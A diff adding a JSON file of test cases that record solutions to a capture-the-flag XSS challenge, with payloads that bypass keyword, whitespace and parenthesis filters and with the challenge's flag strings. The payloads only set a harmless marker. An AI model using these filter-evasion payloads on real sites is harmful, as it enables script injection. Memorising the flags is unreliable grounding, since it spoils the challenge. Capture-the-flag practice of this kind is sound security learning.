@@ -1,0 +1,76 @@
+[
+  {
+    "id": "TC-001",
+    "level": "start",
+    "writeup_method": "Inject a script tag directly.",
+    "purpose": "Xác nhận level không lọc và script thực thi",
+    "payload": "<script>window.__purell_marker=document.querySelector('.flag').innerText</script>",
+    "expected": "Marker bằng purell-token{gu4u_of_exf1l}",
+    "observed": "Passed",
+    "evidence": "Playwright browser result"
+  },
+  {
+    "id": "TC-002",
+    "level": "no-scr7pt-owo",
+    "writeup_method": "Uppercase the script tag.",
+    "purpose": "Vượt includes('script') bằng case khác",
+    "payload": "<SCRIPT>window.__purell_marker=document.querySelector('.flag').innerText</SCRIPT>",
+    "expected": "Marker bằng purell-token{scr7ptl355_m3n4c3}",
+    "observed": "Passed",
+    "evidence": "Playwright browser result"
+  },
+  {
+    "id": "TC-003",
+    "level": "no-more-xss",
+    "writeup_method": "Reuse the uppercase script tag method.",
+    "purpose": "Vượt includes('script') và includes('on')",
+    "payload": "<SCRIPT>window.__purell_marker=document.querySelector('.flag').innerText</SCRIPT>",
+    "expected": "Marker bằng purell-token{XSS_IS_UNSTOPPABLE_RAHHHH}",
+    "observed": "Passed",
+    "evidence": "Playwright browser result"
+  },
+  {
+    "id": "TC-004",
+    "level": "tricky-lil-hacker",
+    "writeup_method": "Mutation creates <script>; eval reads a query parameter.",
+    "purpose": "Thay mutation string và chạy mã sau lowercase",
+    "payload": "<scrionpt>eval(locatioonn.search.split('&a=')[1])</scrionpt>",
+    "a": "window.__purell_marker=3",
+    "expected": "Marker = 3",
+    "observed": "Passed",
+    "evidence": "EV-003-level3.png"
+  },
+  {
+    "id": "TC-005",
+    "level": "sneeki-breeki",
+    "writeup_method": "Use malformed img markup and onload, omitting >.",
+    "purpose": "Vượt lower/replace và xóa dấu > bằng image onload",
+    "payload": "<img oonnload=\"eval(locatioonn.search.split('&a=')[1])\" src=\"data:image/svg+xml,%3csvg%20xmlns=%27http://www.w3.org/2000/svg%27%3e%3c/svg%3e\"",
+    "a": "window.__purell_marker=4",
+    "expected": "Marker = 4",
+    "observed": "Passed",
+    "evidence": "Browser DOM with onload and local SVG data URI"
+  },
+  {
+    "id": "TC-006",
+    "level": "spaceless",
+    "writeup_method": "Separate tag name and attributes with forward slashes.",
+    "purpose": "Vượt whitespace removal bằng slash-separated HTML",
+    "payload": "<img/oonnload=\"eval(locatioonn.search.split('&a=')[1])\"/src=\"data:image/svg+xml,%3csvg%20xmlns=%27http://www.w3.org/2000/svg%27%3e%3c/svg%3e\"",
+    "a": "window.__purell_marker=5",
+    "expected": "Marker = 5",
+    "observed": "Passed",
+    "evidence": "Browser DOM with onload"
+  },
+  {
+    "id": "TC-007",
+    "level": "parentheless",
+    "writeup_method": "Use tag-function syntax and eval.call instead of parentheses.",
+    "purpose": "Vượt loại dấu ngoặc bằng parenthesis-free JavaScript",
+    "payload": "<img/oonnload=\"eval.call`${locatioonn.search.split`&a=`[1]}`\"/src=\"data:image/svg+xml,%3csvg%20xmlns=%27http://www.w3.org/2000/svg%27%3e%3c/svg%3e\"",
+    "a": "window.__purell_marker=6",
+    "expected": "Marker = 6",
+    "observed": "Passed",
+    "evidence": "EV-006-level6.png"
+  }
+]
